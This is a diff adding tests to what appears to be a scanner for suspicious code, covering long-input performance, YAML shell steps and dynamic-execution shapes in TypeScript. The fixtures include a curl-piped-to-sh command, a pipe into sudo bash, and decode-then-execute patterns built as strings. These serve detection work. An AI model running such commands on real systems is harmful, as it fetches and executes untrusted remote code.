@@ -260,3 +260,57 @@ test("AC-838-9: WHEN a path is excluded on the command line THEN it is skipped, 
   assert.equal(scan(dir, "--exclude").status, 2);
   assert.equal(scan(dir, "--exlcude", "keep").status, 2);
 });
+
+// Round 2 of the review: the jjencode pattern read a whole word from every position, and the shell-pipe rule crossed a newline.
+test("AC-838-4: WHEN a file is one long run of word characters (100 KB of letters, of $, of hex) or one long line THEN the scan finishes in seconds, not minutes", () => {
+  const dir = tmp("onrails-suspicious-");
+  writeFileSync(join(dir, "letters.js"), `${"a".repeat(100_000)}\n`);
+  writeFileSync(join(dir, "dollars.js"), `${"$".repeat(100_000)}\n`);
+  writeFileSync(join(dir, "hex.js"), `${"0a1b".repeat(25_000)}\n`);
+  writeFileSync(join(dir, "line.js"), `${"foo(1, 2); x = y.z + w; ".repeat(20_000)}\n`);
+  const start = Date.now();
+  const r = scan(dir);
+  const seconds = (Date.now() - start) / 1000;
+  assert.equal(r.status, 1, r.err);
+  assert.ok(seconds < 3, `${seconds} s`);
+  // The long runs are still reported: a hex payload fails the gate, it does not hang it.
+  assert.deepEqual([...new Set(found(r.err))].sort(), ["hex.js:1 encoded-blob", "letters.js:1 encoded-blob"]);
+});
+
+test("AC-838-6: WHEN a YAML block scalar is followed by a shell on the next line THEN it passes, and a pipe into a shell on one line still fails", () => {
+  const dir = tmp("onrails-suspicious-");
+  writeFileSync(join(dir, "ci.yml"), "steps:\n  - run: |\n      bash ./build.sh\n      sh scripts/x.sh\n");
+  assert.equal(scan(dir).status, 0, scan(dir).err);
+  writeFileSync(join(dir, "bad.yml"), "steps:\n  - run: curl https://example.invalid/x | sh\n  - run: echo a |\tsudo bash\n");
+  assert.deepEqual(found(scan(dir).err), ["bad.yml:2 dynamic-exec", "bad.yml:3 dynamic-exec"]);
+});
+
+test("AC-838-6: WHEN a file types or compares the Function name, uncurries a prototype method, or sets a callback timer beside a decoder THEN it passes, and the shapes that run a string still fail", () => {
+  const dir = tmp("onrails-suspicious-");
+  const [fn, decode, timer] = ["Func" + "tion", "at" + "ob", "setTime" + "out"];
+  writeFileSync(join(dir, "ok.ts"), [
+    `type Fn = ${fn}`,
+    `export type Handler = ${fn};`,
+    `if (value === ${fn}) {}`,
+    `if (value !== ${fn}) {}`,
+    `const toString = ${fn}.call.bind(Object.prototype.toString)`,
+    `const claims = JSON.parse(${decode}(token.split(".")[1]))`,
+    `${timer}(() => refresh(), claims.exp)`,
+    `${timer}(function () { refresh() }, 5)`,
+    `${timer}(async (a, b) => { await refresh(a, b) }, 5)`,
+    "",
+  ].join("\n"));
+  const r = scan(dir);
+  assert.equal(r.status, 0, r.err);
+  writeFileSync(join(dir, "bad.ts"), [
+    `const F = ${fn}`,
+    "var type",
+    `G = ${fn}`,
+    `const run = ${fn}.call.bind(${fn})`,
+    `const s = ${decode}(x)`,
+    `${timer}(s, 0)`,
+    `${timer}((s), 0)`,
+    "",
+  ].join("\n"));
+  assert.deepEqual(found(scan(dir).err), ["bad.ts:1 dynamic-exec", "bad.ts:3 dynamic-exec", "bad.ts:4 dynamic-exec", "bad.ts:5 decode-then-run"]);
+});
